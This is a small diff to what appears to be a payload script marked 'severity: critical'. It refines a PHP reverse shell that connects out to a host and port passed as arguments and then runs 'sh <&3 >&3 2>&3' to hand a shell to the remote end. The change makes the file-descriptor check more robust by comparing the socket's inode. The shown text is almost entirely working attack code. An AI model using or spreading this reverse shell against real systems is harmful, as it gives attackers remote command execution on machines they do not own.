@@ -10,7 +10,8 @@
 # severity: critical
 
 # The technique takes for granted that the connection is descriptor 3, the first one free in a php that has
-# opened nothing else. Where php holds more files it is not, and there is no shell: status 77 says so.
+# opened nothing else. A php with extensions that open files of their own puts it elsewhere, and then there
+# is no shell: status 77 says so.
 exec php -r '$sock=fsockopen($argv[1],(int)$argv[2]);
-if (strpos((string)@readlink("/proc/self/fd/3"),"socket:")!==0) exit(77);
+if ("socket:[".fstat($sock)["ino"]."]"!==(string)@readlink("/proc/self/fd/3")) exit(77);
 exec("sh <&3 >&3 2>&3");' "$1" "$2"
